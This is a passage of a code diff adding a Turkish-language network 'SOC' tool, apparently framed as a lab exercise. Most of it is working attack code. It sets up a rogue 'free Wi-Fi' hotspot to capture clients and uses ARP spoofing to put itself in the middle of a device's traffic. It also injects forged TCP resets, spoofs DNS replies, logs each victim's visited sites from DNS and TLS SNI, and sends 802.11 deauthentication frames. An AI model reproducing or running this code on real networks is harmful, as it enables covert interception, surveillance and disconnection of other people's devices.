+        except Exception:
+            pass
+        return "", ""
+
+    # RDP (3389) X.224 Connection Request
+    if port == 3389:
+        try:
+            with socket.create_connection((ip, port), timeout=0.8) as s:
+                s.settimeout(0.8)
+                rdp_req = bytes.fromhex("030000130ee000000000000100080003000000")
+                s.sendall(rdp_req)
+                resp = s.recv(64)
+                if len(resp) >= 11 and resp[0] == 0x03:
+                    return "Microsoft RDP (TLS/CredSSP)", f"TPKT Yanıtı ({len(resp)} bayt)"
+        except Exception:
+            pass
+        return "", ""
+
+    # Standart TCP yoklaması (HTTP, RTSP, SSH, FTP, SMTP, VNC, vb.)
+    try:
+        with socket.create_connection((ip, port), timeout=0.8) as s:
+            s.settimeout(0.8)
+            if port in (80, 8080, 5000, 8008, 631):
+                req = f"HEAD / HTTP/1.1\r\nHost: {ip}\r\nUser-Agent: NetGuard-SOC/5.0\r\nConnection: close\r\n\r\n"
+                s.sendall(req.encode("ascii", errors="ignore"))
+            elif port == 554:
+                s.sendall(f"OPTIONS rtsp://{ip}:554/ RTSP/1.0\r\nCSeq: 1\r\n\r\n".encode("ascii"))
+            raw = s.recv(1024)
+            if port == 23:
+                cleaned = bytes(b for b in raw if 32 <= b <= 126 or b in (10, 13))
+                data = cleaned.decode("ascii", errors="ignore").strip()
+            else:
+                data = raw.decode("utf-8", errors="ignore").strip()
+            ver = _parse_version_from_text(port, data)
+            first_line = data.splitlines()[0].strip() if data else ""
+            return ver, first_line[:80]
+    except Exception:
+        return "", ""
+
+
+def open_ports(ip):
+    found = []
+    for p in PORTS:
+        try:
+            with socket.create_connection((ip, p), timeout=0.18):
+                found.append(p)
+        except OSError:
+            pass
+    return found
+
+
+def _find_nmap_bin():
+    """Sistemde kurulu nmap ikili dosyasının yolunu bulur."""
+    found = shutil.which("nmap")
+    if found:
+        return found
+    if IS_WIN:
+        for cand in (
+            r"C:\Program Files (x86)\Nmap\nmap.exe",
+            r"C:\Program Files\Nmap\nmap.exe",
+        ):
+            if os.path.exists(cand):
+                return cand
+    return None
+
+
+def get_active_wifi_context(target_ip=""):
+    """Taramanın yapıldığı ağ (SSID/Alt Ağ) ve Wi-Fi/Ağ adaptörü bilgisini döndürür."""
+    tr = CTX.get("traffic")
+    sc = CTX.get("scanner")
+    fw = CTX.get("fake_wifi")
+
+    iface = tr.iface if tr else "-"
+    subnet = str(sc.net) if sc else "-"
+    ssid = ""
+    adapter = ""
+
+    if target_ip.startswith("192.168.137.") and fw and fw.active:
+        iface = fw.virtual_iface or iface
+        subnet = "192.168.137.0/24"
+        ssid = f"{fw.ssid} (Sahte Wi-Fi)"
+        adapter = "Microsoft Wi-Fi Direct Virtual Adapter"
+    elif IS_WIN:
+        out = run(["netsh", "wlan", "show", "interfaces"], timeout=2.5)
+        m_desc = re.search(r"^\s*(?:Description|Açıklama)\s*:\s*(.+)$", out, re.M | re.I)
+        m_ssid = re.search(r"^\s*SSID\s*:\s*(.+)$", out, re.M | re.I)
+        if m_desc:
+            adapter = m_desc.group(1).strip()
+        if m_ssid:
+            ssid = m_ssid.group(1).strip()
+
+    return {
+        "iface": iface,
+        "adapter": adapter or iface,
+        "ssid": ssid or "Kablolu / Yerel Ağ",
+        "subnet": subnet,
+    }
+
+
+def _run_nmap_sv(ip):
+    """Nmap -sV ile PORT, STATE, SERVICE, VERSION taraması yapar."""
+    nmap_bin = _find_nmap_bin()
+    if not nmap_bin:
+        return None, None
+    try:
+        cmd = [nmap_bin, "-sV", "-T4", "--open", "--version-intensity", "5", ip]
+        out = run(cmd, timeout=45)
+        if not out or "Nmap scan report" not in out:
+            return None, None
+        found = []
+        pat = re.compile(r"^(\d+)/(tcp|udp)\s+(\S+)\s+(\S+)(?:\s+(.*))?$")
+        for line in out.splitlines():
+            m = pat.match(line.strip())
+            if not m:
+                continue
+            p_num = int(m.group(1))
+            proto = m.group(2)
+            state = m.group(3)
+            service = m.group(4)
+            version = (m.group(5) or "").strip()
+            found.append({
+                "port": p_num,
+                "proto": proto,
+                "port_str": f"{p_num}/{proto}",
+                "state": state,
+                "service": service,
+                "version": version or "Sürüm tespit edilemedi",
+                "banner": ""
+            })
+        return found, "Nmap -sV"
+    except Exception:
+        return None, None
+
+
+def deep_scan_device(ip):
+    """Seçilen tek IP için Nmap -sV (varsa) veya paralel dahili probe ile PORT/STATE/SERVICE/VERSION taraması yapar."""
+    net_info = get_active_wifi_context(ip)
+    nmap_ports, engine = _run_nmap_sv(ip)
+
+    if nmap_ports is not None:
+        found = nmap_ports
+    else:
+        engine = "Dahili Active Probe (Nmap kurulu değil)"
+
+        def check_port(p):
+            try:
+                with socket.create_connection((ip, p), timeout=0.4):
+                    pass
+            except OSError:
+                return None
+            version, banner = probe_service_banner(ip, p)
+            return {
+                "port": p,
+                "proto": "tcp",
+                "port_str": f"{p}/tcp",
+                "state": "open",
+                "service": PORT_NAMES.get(p, "unknown"),
+                "version": version or "Sürüm tespit edilemedi",
+                "banner": banner
+            }
+
+        with ThreadPoolExecutor(16) as ex:
+            results = list(ex.map(check_port, PORTS))
+        found = [r for r in results if r is not None]
+
+    lat = ping_once(ip, 1000)
+    host = hostname_of(ip)
+    return {
+        "ip": ip,
+        "ports": found,
+        "ping_ms": lat,
+        "hostname": host,
+        "engine": engine,
+        "network_info": net_info,
+    }
+
+
+def guess_type(ip, mac, vendor, host, ports, http_title, gateway, own_ip):
+    if ip == own_ip:
+        return "Bu Bilgisayar (Admin)"
+    if ip == gateway:
+        return "Modem / Gateway"
+    if http_title:
+        return f"Web ({http_title})"
+    if 62078 in ports:
+        return "iPhone / iPad"
+    if 554 in ports:
+        return "IP Kamera"
+    if 9100 in ports or 631 in ports:
+        return "Yazıcı"
+    if 8008 in ports or 8009 in ports:
+        return "Chromecast / Smart TV"
+    h = host.lower()
+    for key, label in [("iphone", "iPhone"), ("ipad", "iPad"),
+                       ("macbook", "MacBook"), ("android", "Android Telefon"),
+                       ("galaxy", "Samsung Telefon"), ("desktop", "Masaüstü PC"),
+                       ("laptop", "Dizüstü PC"), ("tv", "Akıllı TV"),
+                       ("xbox", "Xbox"), ("playstation", "PlayStation"),
+                       ("printer", "Yazıcı"), ("esp", "IoT Cihaz")]:
+        if key in h:
+            return label
+    v = vendor.lower()
+    for key, label in VENDOR_HINTS:
+        if key in v:
+            return label
+    if 445 in ports or 3389 in ports:
+        return "Windows Bilgisayar"
+    if 22 in ports:
+        return "Linux / Sunucu"
+    try:
+        if int(mac[1], 16) & 2:
+            return "Mobil Cihaz (Gizli MAC)"
+    except (ValueError, IndexError):
+        pass
+    return "Bilinmiyor"
+
+
+# ---------------------------------------------------------------- Sahte Wi-Fi (Rogue AP / Hotspot) Yöneticisi
+class FakeWifiManager:
+    def __init__(self):
+        self.active = False
+        self.ssid = "Ucretsiz_WiFi_5G"
+        self.password = "12345678"
+        self.virtual_iface = None
+        self.virtual_ip = None
+
+    def get_status(self):
+        if not IS_WIN:
+            return {"active": False, "ssid": self.ssid, "password": self.password,
+                    "clients": 0, "virtual_iface": None, "virtual_ip": None}
+        ps = (
+            "$cp = [Windows.Networking.Connectivity.NetworkInformation,Windows.Networking.Connectivity,ContentType=WindowsRuntime]::GetInternetConnectionProfile();"
+            "if($cp){"
+            "$tm = [Windows.Networking.NetworkOperators.NetworkOperatorTetheringManager,Windows.Networking.NetworkOperators,ContentType=WindowsRuntime]::CreateFromConnectionProfile($cp);"
+            "Write-Output ('STATE:' + $tm.TetheringOperationalState);"
+            "Write-Output ('CLIENTS:' + $tm.ClientCount);"
+            "Write-Output ('SSID:' + $tm.GetCurrentAccessPointConfiguration().Ssid);"
+            "}"
+        )
+        out = run(["powershell", "-NoProfile", "-Command", ps], timeout=5)
+        state = "Off"
+        clients = 0
+        cur_ssid = self.ssid
+        for line in out.splitlines():
+            if line.startswith("STATE:"):
+                state = line.split(":", 1)[1].strip()
+            elif line.startswith("CLIENTS:"):
+                try:
+                    clients = int(line.split(":", 1)[1].strip())
+                except ValueError:
+                    pass
+            elif line.startswith("SSID:"):
+                val = line.split(":", 1)[1].strip()
+                if val:
+                    cur_ssid = val
+
+        self.active = (state == "On")
+        self._detect_virtual_adapter()
+        return {
+            "active": self.active,
+            "ssid": cur_ssid,
+            "password": self.password,
+            "clients": clients,
+            "virtual_iface": self.virtual_iface,
+            "virtual_ip": self.virtual_ip,
+        }
+
+    def _detect_virtual_adapter(self):
+        self.virtual_iface = None
+        self.virtual_ip = None
+        for n, addrs in psutil.net_if_addrs().items():
+            for a in addrs:
+                if a.family == socket.AF_INET and a.address.startswith("192.168.137."):
+                    self.virtual_iface = n
+                    self.virtual_ip = a.address
+                    return
+
+    def start(self, ssid: str, password: str):
+        if not IS_WIN:
+            return False, "Windows dışı sistemlerde hostapd kullanılmalıdır."
+        ssid = (ssid or "Ucretsiz_WiFi").strip()[:32]
+        password = (password or "12345678").strip()
+        if len(password) < 8:
+            return False, "Wi-Fi şifresi en az 8 karakter olmalıdır."
+        self.ssid = ssid
+        self.password = password
+
+        ps = f"""
+        Add-Type -AssemblyName System.Runtime.WindowsRuntime
+        $asTaskGeneric = ([System.WindowsRuntimeSystemExtensions].GetMethods() | Where-Object {{ $_.Name -eq 'AsTask' -and $_.GetParameters().Count -eq 1 -and $_.GetParameters()[0].ParameterType.Name -eq 'IAsyncOperation`1' }})[0]
+        Function Await($WinRtTask, $ResultType) {{
+            $asTask = $asTaskGeneric.MakeGenericMethod($ResultType)
+            $netTask = $asTask.Invoke($null, @($WinRtTask))
+            $netTask.Wait(-1) | Out-Null
+            $netTask.Result
+        }}
+        $cp = [Windows.Networking.Connectivity.NetworkInformation,Windows.Networking.Connectivity,ContentType=WindowsRuntime]::GetInternetConnectionProfile()
+        $tm = [Windows.Networking.NetworkOperators.NetworkOperatorTetheringManager,Windows.Networking.NetworkOperators,ContentType=WindowsRuntime]::CreateFromConnectionProfile($cp)
+        $cfg = $tm.GetCurrentAccessPointConfiguration()
+        $cfg.Ssid = '{ssid.replace("'", "''")}'
+        $cfg.Passphrase = '{password.replace("'", "''")}'
+        $action = $tm.ConfigureAccessPointAsync($cfg)
+        $action.AsTask().Wait() | Out-Null
+        $res = Await ($tm.StartTetheringAsync()) ([Windows.Networking.NetworkOperators.NetworkOperatorTetheringOperationResult])
+        Write-Output $res.Status
+        """
+        out = run(["powershell", "-NoProfile", "-Command", ps], timeout=12)
+        if "Success" in out or "InProgress" in out:
+            self.active = True
+            time.sleep(1.0)
+            self._detect_virtual_adapter()
+            set_ip_forwarding(True)
+            add_event("yeni", f"Sahte Wi-Fi (Rogue AP) başlatıldı: '{ssid}' (IP: {self.virtual_ip or '192.168.137.1'})")
+            return True, f"Sahte Wi-Fi '{ssid}' aktif edildi!"
+        return False, f"Başlatılamadı (Wi-Fi adaptörünüz Hotspot desteklemiyor olabilir): {out.strip()}"
+
+    def stop(self):
+        if not IS_WIN:
+            return True, "Durduruldu"
+        ps = """
+        Add-Type -AssemblyName System.Runtime.WindowsRuntime
+        $asTaskGeneric = ([System.WindowsRuntimeSystemExtensions].GetMethods() | Where-Object { $_.Name -eq 'AsTask' -and $_.GetParameters().Count -eq 1 -and $_.GetParameters()[0].ParameterType.Name -eq 'IAsyncOperation`1' })[0]
+        Function Await($WinRtTask, $ResultType) {
+            $asTask = $asTaskGeneric.MakeGenericMethod($ResultType)
+            $netTask = $asTask.Invoke($null, @($WinRtTask))
+            $netTask.Wait(-1) | Out-Null
+            $netTask.Result
+        }
+        $cp = [Windows.Networking.Connectivity.NetworkInformation,Windows.Networking.Connectivity,ContentType=WindowsRuntime]::GetInternetConnectionProfile()
+        $tm = [Windows.Networking.NetworkOperators.NetworkOperatorTetheringManager,Windows.Networking.NetworkOperators,ContentType=WindowsRuntime]::CreateFromConnectionProfile($cp)
+        $res = Await ($tm.StopTetheringAsync()) ([Windows.Networking.NetworkOperators.NetworkOperatorTetheringOperationResult])
+        Write-Output $res.Status
+        """
+        run(["powershell", "-NoProfile", "-Command", ps], timeout=10)
+        self.active = False
+        add_event("bilgi", "Sahte Wi-Fi (Rogue AP) yayını durduruldu.")
+        return True, "Sahte Wi-Fi durduruldu"
+
+
+# ---------------------------------------------------------------- DPI & Hibrit Ağ Kesici / İzleyici
+def extract_tls_sni(payload: bytes) -> str:
+    try:
+        if len(payload) < 43 or payload[0] != 0x16 or payload[5] != 0x01:
+            return ""
+        idx = 43
+        sess_len = payload[idx]
+        idx += 1 + sess_len
+        if idx + 2 > len(payload):
+            return ""
+        cs_len = int.from_bytes(payload[idx:idx + 2], "big")
+        idx += 2 + cs_len
+        if idx + 1 > len(payload):
+            return ""
+        comp_len = payload[idx]
+        idx += 1 + comp_len
+        if idx + 2 > len(payload):
+            return ""
+        ext_end = idx + 2 + int.from_bytes(payload[idx:idx + 2], "big")
+        idx += 2
+        while idx + 4 <= ext_end and idx + 4 <= len(payload):
+            ext_type = int.from_bytes(payload[idx:idx + 2], "big")
+            ext_len = int.from_bytes(payload[idx + 2:idx + 4], "big")
+            idx += 4
+            if ext_type == 0x0000 and idx + 5 <= len(payload):
+                name_len = int.from_bytes(payload[idx + 3:idx + 5], "big")
+                if idx + 5 + name_len <= len(payload):
+                    return payload[idx + 5:idx + 5 + name_len].decode("ascii", errors="ignore")
+            idx += ext_len
+    except Exception:
+        pass
+    return ""
+
+
+class DeviceInspector:
+    def __init__(self, iface, gateway_ip, own_ip, own_mac):
+        self.iface = iface
+        self.gateway_ip = gateway_ip
+        self.own_ip = own_ip
+        self.own_mac = own_mac.replace("-", ":").lower()
+        self.modes = {}            # ip -> {"mode": "block"|"watch"|"throttle", "mac": "..."}
+        self.blocked_domains = {}
+        self.dev_stats = {}
+        self.gw_mac = None
+        self.lock = threading.Lock()
+        self.stop_event = threading.Event()
+        self.sniffer = None
+        self.hotspot_sniffer = None
+        self.last_dns_seen = {}
+        self.last_conn_seen = {}
+        self.last_passive_scan = 0.0
+        self._arp_err_logged = False
+
+        if HAS_SCAPY:
+            threading.Thread(target=self._arp_loop, daemon=True).start()
+            self._start_sniffer()
+
+    def _ensure_dev(self, ip):
+        if ip not in self.dev_stats:
+            self.dev_stats[ip] = {
+                "rx": 0, "tx": 0, "prev_rx": 0, "prev_tx": 0,
+                "down_kbps": 0.0, "up_kbps": 0.0,
+                "peak_down_kbps": 0.0, "peak_up_kbps": 0.0,
+                "history": deque(maxlen=DEV_HIST_LEN),
+                "timeline": deque(maxlen=200),
+                "sites": deque(maxlen=120),
+                "remote_ips": deque(maxlen=50),
+                "app_hits": Counter(),
+                "current_app": "Bekleniyor...",
+            }
+        return self.dev_stats[ip]
+
+    def _get_device_label(self, ip):
+        sc = CTX.get("scanner")
+        if sc:
+            for d in sc.devices:
+                if d["ip"] == ip:
+                    return d.get("alias") or d.get("hostname") or d.get("device_type") or ip
+        return ip
+
+    def _add_step(self, ip, step_type, title, detail=""):
+        st = self._ensure_dev(ip)
+        now_str = datetime.now().strftime("%H:%M:%S")
+        if st["timeline"] and st["timeline"][0]["title"] == title and st["timeline"][0]["type"] == step_type:
+            st["timeline"][0]["time"] = now_str
+            st["timeline"][0]["count"] = st["timeline"][0].get("count", 1) + 1
+            return
+        st["timeline"].appendleft({
+            "time": now_str,
+            "type": step_type,
+            "title": title,
+            "detail": detail,
+            "count": 1
+        })
+
+    def _start_sniffer(self):
+        try:
+            self.sniffer = AsyncSniffer(
+                iface=self.iface,
+                prn=self._on_packet,
+                store=False
+            )
+            self.sniffer.start()
+        except Exception as e:
+            add_event("uyarı", f"Paket dinleyici başlatılamadı (Npcap kontrol edin): {e}")
+
+    def attach_hotspot_sniffer(self, v_iface):
+        if not HAS_SCAPY or not v_iface or self.hotspot_sniffer:
+            return
+        try:
+            self.hotspot_sniffer = AsyncSniffer(
+                iface=v_iface,
+                prn=self._on_packet,
+                store=False
+            )
+            self.hotspot_sniffer.start()
+            add_event("bilgi", f"Sahte Wi-Fi arayüzü dinlemeye bağlandı: {v_iface}")
+        except Exception:
+            pass
+
+    def _record_site(self, src_ip, raw_domain, proto="DNS"):
+        raw_domain = raw_domain.rstrip(".").lower()
+        if not raw_domain or "." not in raw_domain or raw_domain.endswith(".arpa") or raw_domain.endswith(".local"):
+            return
+
+        clean_site, brand, is_noise = parse_clean_site(raw_domain)
+
+        blocked_set = self.blocked_domains.get(src_ip, set())
+        is_blocked = any(
+            clean_site == b or clean_site.endswith("." + b) or
+            raw_domain == b or raw_domain.endswith("." + b)
+            for b in blocked_set
+        )
+
+        now_ts = time.monotonic()
+        key = (src_ip, clean_site)
+        if now_ts - self.last_dns_seen.get(key, 0) < 4.0 and not is_blocked:
+            return
+        self.last_dns_seen[key] = now_ts
+
+        now_str = datetime.now().strftime("%H:%M:%S")
+        dev_name = self._get_device_label(src_ip)
+        st = self._ensure_dev(src_ip)
+
+        if not is_noise:
+            st["app_hits"][brand] += 1
+            st["current_app"] = f"{brand} ({clean_site})"
+
+        entry = {
+            "time": now_str,
+            "ip": src_ip,
+            "device_name": dev_name,
+            "site": clean_site,
+            "raw_domain": raw_domain,
+            "brand": brand,
+            "is_noise": is_noise,
+            "proto": "ENGELLENDİ" if is_blocked else proto
+        }
+        DNS_LOGS.appendleft(entry)
+
+        if not st["sites"] or st["sites"][0]["site"] != clean_site:
+            st["sites"].appendleft(entry)
+
+        if is_blocked:
+            self._add_step(src_ip, "BLOCK", f"Engelli Siteye Erişim Engellendi: {clean_site}", f"Ham: {raw_domain}")
+        elif not is_noise:
+            self._add_step(src_ip, "APP", f"{brand} ({clean_site})", f"{proto} · {raw_domain}")
+
+    def _on_packet(self, pkt):
+        if pkt.haslayer(ARP):
+            src_ip = pkt[ARP].psrc
+            sc = CTX.get("scanner")
+            if sc and src_ip not in sc.cache and src_ip != "0.0.0.0":
+                now_m = time.monotonic()
+                if now_m - self.last_passive_scan > 3.0 and not sc.scanning:
+                    self.last_passive_scan = now_m
+                    threading.Thread(target=sc.scan, daemon=True).start()
+            return
+
+        if not pkt.haslayer(IP) or not pkt.haslayer(Ether):
+            return
+
+        eth_src = pkt[Ether].src.lower()
+        eth_dst = pkt[Ether].dst.lower()
+        ip_l = pkt[IP]
+        src, dst = ip_l.src, ip_l.dst
+        length = len(pkt)
+
+        with self.lock:
+            src_info = self.modes.get(src)
+            dst_info = self.modes.get(dst)
+
+        src_mode = src_info["mode"] if src_info else None
+        dst_mode = dst_info["mode"] if dst_info else None
+
+        # Ağdan Atılan Cihaz İçin Agresif TCP RST + ICMP Unreachable
+        if (src_mode == "block" or dst_mode == "block") and pkt.haslayer(TCP):
+            tcp_l = pkt[TCP]
+            if not (tcp_l.flags & 0x04):
+                try:
+                    rst = IP(src=dst, dst=src) / TCP(
+                        sport=tcp_l.dport, dport=tcp_l.sport,
+                        seq=tcp_l.ack, ack=tcp_l.seq + 1, flags="RA"
+                    )
+                    send(rst, iface=self.iface)
+                except Exception:
+                    pass
+            return
+
+        # Hız Sınırlama (Throttle) Modu: Paketlerin %65'ini düşür ve TCP penceresini daralt
+        if (src_mode == "throttle" or dst_mode == "throttle") and pkt.haslayer(TCP):
+            if random.random() < 0.65:
+                tcp_l = pkt[TCP]
+                if not (tcp_l.flags & 0x04):
+                    try:
+                        rst = IP(src=dst, dst=src) / TCP(
+                            sport=tcp_l.dport, dport=tcp_l.sport,
+                            seq=tcp_l.ack, ack=tcp_l.seq + 1, flags="R"
+                        )
+                        send(rst, iface=self.iface)
+                    except Exception:
+                        pass
+                return
+
+        if src != self.gateway_ip and not src.startswith(("224.", "239.", "255.")):
+            if src_info is None or eth_src == src_info["mac"]:
+                self._ensure_dev(src)["tx"] += length
+
+        if dst != self.gateway_ip and not dst.startswith(("224.", "239.", "255.")):
+            if dst_info is None or eth_dst == dst_info["mac"]:
+                self._ensure_dev(dst)["rx"] += length
+
+        if src_mode in ("watch", "throttle") and eth_src == src_info["mac"]:
+            if dst not in (self.gateway_ip, self.own_ip) and not dst.startswith(("192.168.", "10.", "172.", "224.", "239.", "255.")):
+                now_m = time.monotonic()
+                ckey = (src, dst)
+                if now_m - self.last_conn_seen.get(ckey, 0) > 8.0:
+                    self.last_conn_seen[ckey] = now_m
+                    port_info = ""
+                    if pkt.haslayer(TCP):
+                        port_info = f"TCP:{pkt[TCP].dport}"
+                    elif pkt.haslayer(UDP):
+                        port_info = f"UDP:{pkt[UDP].dport}"
+                    st = self._ensure_dev(src)
+                    st["remote_ips"].appendleft({"time": datetime.now().strftime("%H:%M:%S"), "ip": dst, "proto": port_info})
+                    self._add_step(src, "CONN", f"Dış Sunucu Bağlantısı: {dst}", port_info)
+
+        if pkt.haslayer(DNS) and pkt.haslayer(DNSQR) and pkt[DNS].qr == 0:
+            if src_info and eth_src != src_info["mac"]:
+                return
+            try:
+                qname = pkt[DNSQR].qname.decode("utf-8", errors="ignore")
+                self._record_site(src, qname, "DNS")
+
+                clean_d = qname.rstrip(".").lower()
+                clean_root, _, _ = parse_clean_site(clean_d)
+                blocked_set = self.blocked_domains.get(src, set())
+                if any(clean_d == b or clean_d.endswith("." + b) or clean_root == b for b in blocked_set):
+                    if pkt.haslayer(UDP):
+                        spoof_pkt = (
+                            IP(dst=src, src=dst) /
+                            UDP(dport=pkt[UDP].sport, sport=53) /
+                            DNS(id=pkt[DNS].id, qr=1, aa=1, qd=pkt[DNS].qd,
+                                an=DNSRR(rrname=pkt[DNSQR].qname, ttl=10, rdata="0.0.0.0"))
+                        )
+                        send(spoof_pkt, iface=self.iface)
+            except Exception:
+                pass
+
+        elif pkt.haslayer(TCP) and pkt[TCP].dport == 443 and len(pkt[TCP].payload) > 40:
+            if src_info and eth_src != src_info["mac"]:
+                return
+            sni = extract_tls_sni(bytes(pkt[TCP].payload))
+            if sni:
+                self._record_site(src, sni, "HTTPS")
+
+        elif pkt.haslayer(TCP) and pkt[TCP].dport == 80 and len(pkt[TCP].payload) > 10:
+            if src_info and eth_src != src_info["mac"]:
+                return
+            try:
+                raw = bytes(pkt[TCP].payload).decode("utf-8", errors="ignore")
+                m = re.search(r"^Host:\s*([^\r\n:]+)", raw, re.M | re.I)
+                if m:
+                    self._record_site(src, m.group(1).strip(), "HTTP")
+            except Exception:
+                pass
+
+    def tick_rates(self, dt):
+        if dt <= 0:
+            return
+        for ip, st in list(self.dev_stats.items()):
+            drx = max(0, st["rx"] - st["prev_rx"])
+            dtx = max(0, st["tx"] - st["prev_tx"])
+            dk = round((drx * 8 / 1000) / dt, 1)
+            uk = round((dtx * 8 / 1000) / dt, 1)
+            st["down_kbps"] = dk
+            st["up_kbps"] = uk
+            st["peak_down_kbps"] = max(st["peak_down_kbps"], dk)
+            st["peak_up_kbps"] = max(st["peak_up_kbps"], uk)
+            st["prev_rx"] = st["rx"]
+            st["prev_tx"] = st["tx"]
+            st["history"].append({"d": dk, "u": uk})
+
+    def _get_gw_mac(self):
+        if not self.gw_mac and self.gateway_ip and HAS_SCAPY:
+            self.gw_mac = getmacbyip(self.gateway_ip)
+        return self.gw_mac
+
+    def set_mode(self, target_ip, target_mac, mode):
+        if not HAS_SCAPY:
+            return False, "Scapy yüklü değil (pip install scapy)"
+        if target_ip in (self.own_ip, self.gateway_ip):
+            return False, "Modem veya kendi bilgisayarınız üzerinde bu işlem yapılamaz!"
+
+        if mode == "normal":
+            return self.release(target_ip)
+
+        clean_mac = target_mac.replace("-", ":").lower()
+        with self.lock:
+            self.modes[target_ip] = {"mode": mode, "mac": clean_mac}
+            has_pass = any(v["mode"] in ("watch", "throttle") for v in self.modes.values())
+
+        if mode == "block":
+            set_ip_forwarding(has_pass)
+            set_fw_block(target_ip, True)
+            self._send_spoof_burst(target_ip, clean_mac)
+            self._add_step(target_ip, "MODE", "Ağ Bağlantısı Kesildi", "ARP Spoof + Firewall + TCP RST")
+            add_event("uyarı", f"LAB: {target_ip} cihazı ağdan atıldı!")
+            return True, "Cihaz ağdan atıldı"
+        elif mode == "throttle":
+            set_fw_block(target_ip, False)
+            set_ip_forwarding(True)
+            self._send_spoof_burst(target_ip, clean_mac)
+            self._add_step(target_ip, "MODE", "Bağlantı Hızı Kısıtlandı (QoS)", "Paket Geciktirme / Düşürme Aktif")
+            add_event("uyarı", f"LAB: {target_ip} cihazının internet hızı sınırlandırıldı")
+            return True, "Hız sınırlama aktif"
+        else:
+            set_fw_block(target_ip, False)
+            set_ip_forwarding(True)
+            self._send_spoof_burst(target_ip, clean_mac)
+            self._add_step(target_ip, "MODE", "Gerçek İnternet Trafiği İzleniyor", "MITM Köprüsü + IP Forwarding Aktif")
+            add_event("yeni", f"LAB: {target_ip} gerçek internet trafiği izlemeye alındı")
+            return True, "Canlı trafik izleme aktif"
+
+    def send_deauth_burst(self, target_mac, ap_mac=None):
+        """Monitor mod destekli adaptör varsa 802.11 Deauthentication paketi gönderir."""
+        if not HAS_SCAPY:
+            return False, "Scapy yüklü değil"
+        bssid = (ap_mac or self._get_gw_mac() or "ff:ff:ff:ff:ff:ff").replace("-", ":").lower()
+        client = target_mac.replace("-", ":").lower()
+        try:
+            pkt = RadioTap() / Dot11(addr1=client, addr2=bssid, addr3=bssid) / Dot11Deauth(reason=7)
+            sendp(pkt, iface=self.iface, count=20, inter=0.02)
+            add_event("uyarı", f"802.11 Deauth çerçevesi gönderildi: {client} (BSSID: {bssid})")
+            return True, "802.11 Deauth paketleri gönderildi (Monitor Mode adaptör gerektirir)"
+        except Exception as e:
+            return False, f"802.11 Deauth gönderilemedi (Standart Windows Wi-Fi kartları Monitor Mode desteklemez): {e}"
+
+    def _send_spoof_burst(self, t_ip, t_mac):
+        if not HAS_SCAPY:
+            return
+        gw_mac = self._get_gw_mac()
+        try:
+            p1 = Ether(dst=t_mac) / ARP(op=2, pdst=t_ip, hwdst=t_mac,
+                                        psrc=self.gateway_ip, hwsrc=self.own_mac)
+            sendp(p1, iface=self.iface, count=6, inter=0.04)
+            if gw_mac:
+                p2 = Ether(dst=gw_mac) / ARP(op=2, pdst=self.gateway_ip, hwdst=gw_mac,
+                                             psrc=t_ip, hwsrc=self.own_mac)
+                sendp(p2, iface=self.iface, count=6, inter=0.04)
+        except Exception as e:
+            if not self._arp_err_logged:
+                self._arp_err_logged = True
+                add_event("uyarı", f"ARP gönderim hatası (Yönetici/Npcap kontrol edin): {e}")
+
+    def toggle_domain_block(self, target_ip, domain, action="add"):
+        domain = domain.strip().lower().replace("https://", "").replace("http://", "").split("/")[0]
+        if domain.startswith("www."):
+            domain = domain[4:]
+        if not domain:
+            return False, "Geçersiz alan adı"
+        s = self.blocked_domains.setdefault(target_ip, set())
+        if action == "add":
+            s.add(domain)
+            self._add_step(target_ip, "BLOCK", f"Site Engeli Eklendi: {domain}", "DNS Sinkhole")
+            add_event("uyarı", f"LAB: {target_ip} için '{domain}' engellendi")
+        else:
+            s.discard(domain)
+            self._add_step(target_ip, "MODE", f"Site Engeli Kaldırıldı: {domain}", "DNS Sinkhole")
+            add_event("bilgi", f"LAB: {target_ip} için '{domain}' engeli kaldırıldı")
+        return True, "Güncellendi"
+
+    def release(self, target_ip):
+        with self.lock:
+            info = self.modes.pop(target_ip, None)
+            has_pass = any(v["mode"] in ("watch", "throttle") for v in self.modes.values())
+
+        set_fw_block(target_ip, False)
+        set_ip_forwarding(has_pass)
+
+        if info and HAS_SCAPY:
+            t_mac = info["mac"]
+            gw_mac = self._get_gw_mac()
+            if gw_mac:
+                pkt1 = Ether(dst=t_mac) / ARP(op=2, pdst=target_ip, hwdst=t_mac,
+                                              psrc=self.gateway_ip, hwsrc=gw_mac)
+                pkt2 = Ether(dst=gw_mac) / ARP(op=2, pdst=self.gateway_ip, hwdst=gw_mac,
+                                               psrc=target_ip, hwsrc=t_mac)
+                sendp([pkt1, pkt2], iface=self.iface, count=6, inter=0.04)
+            self._add_step(target_ip, "MODE", "Normal Ağ Akışına Dönüldü", "ARP Tablosu Onarıldı")
+            add_event("bilgi", f"LAB: {target_ip} normal ağ akışına döndürüldü")
+        return True, "Normal moda dönüldü"
+
+    def release_all(self):
+        with self.lock:
+            ips = list(self.modes.keys())
+        for ip in ips:
+            self.release(ip)
+        set_ip_forwarding(False)
+        for sn in (self.sniffer, self.hotspot_sniffer):
+            if sn:
+                try:
+                    sn.stop()
+                except Exception:
+                    pass
+
+    def _arp_loop(self):
+        while not self.stop_event.is_set():
+            with self.lock:
+                targets = list(self.modes.items())
+            if targets:
+                gw_mac = self._get_gw_mac()
+                for t_ip, info in targets:
+                    t_mac = info["mac"]
+                    try:
+                        p1 = Ether(dst=t_mac) / ARP(op=2, pdst=t_ip, hwdst=t_mac,
+                                                    psrc=self.gateway_ip, hwsrc=self.own_mac)
+                        sendp(p1, iface=self.iface)
+                        if gw_mac:
+                            p2 = Ether(dst=gw_mac) / ARP(op=2, pdst=self.gateway_ip, hwdst=gw_mac,
+                                                         psrc=t_ip, hwsrc=self.own_mac)
+                            sendp(p2, iface=self.iface)
+                    except Exception as e:
+                        if not self._arp_err_logged:
+                            self._arp_err_logged = True
+                            add_event("uyarı", f"ARP döngü hatası: {e}")
+            self.stop_event.wait(0.25)
+
+
+# ---------------------------------------------------------------- tarayıcı (Ana Ağ + Sahte Wi-Fi Ağı)
+class Scanner:
+    def __init__(self, net, gateway, own_ip, own_mac, json_path):
+        self.net, self.gateway = net, gateway
+        self.own_ip, self.own_mac = own_ip, own_mac
+        self.json_path = json_path
+        self.devices, self.cache = [], {}
+        self.known_macs = set()
+        self.prev_active = set()
+        self.first_scan = True
+        self.scanning, self.last_scan = False, None
+
+    def scan(self):
+        if self.scanning:
+            return
+        self.scanning = True
+        try:
+            networks = [self.net]
+            # Sahte Wi-Fi (192.168.137.0/24) aktifse onu da tarama listesine ekle
+            fw = CTX.get("fake_wifi")
+            if fw and fw.active and fw.virtual_ip:
+                try:
